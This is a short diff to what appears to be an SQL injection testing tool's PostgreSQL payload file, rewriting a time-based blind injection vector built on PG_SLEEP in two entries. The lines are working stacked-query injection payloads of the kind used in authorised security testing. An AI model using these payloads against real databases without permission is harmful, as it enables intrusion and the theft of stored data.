@@ -130,7 +130,7 @@
         <risk>1</risk>
         <clause>1-8</clause>
         <where>1</where>
-        <vector>;SELECT (CASE WHEN ([INFERENCE]) THEN (SELECT [RANDNUM] FROM PG_SLEEP([SLEEPTIME])) ELSE [RANDNUM] END)</vector>
+        <vector>;SELECT [RANDNUM] FROM PG_SLEEP(CASE WHEN ([INFERENCE]) THEN [SLEEPTIME] ELSE 0 END)</vector>
         <request>
             <payload>;SELECT PG_SLEEP([SLEEPTIME])</payload>
             <comment>--</comment>
@@ -151,7 +151,7 @@
         <risk>1</risk>
         <clause>1-8</clause>
         <where>1</where>
-        <vector>;SELECT (CASE WHEN ([INFERENCE]) THEN (SELECT [RANDNUM] FROM PG_SLEEP([SLEEPTIME])) ELSE [RANDNUM] END)</vector>
+        <vector>;SELECT [RANDNUM] FROM PG_SLEEP(CASE WHEN ([INFERENCE]) THEN [SLEEPTIME] ELSE 0 END)</vector>
         <request>
             <payload>;SELECT PG_SLEEP([SLEEPTIME])</payload>
         </request>
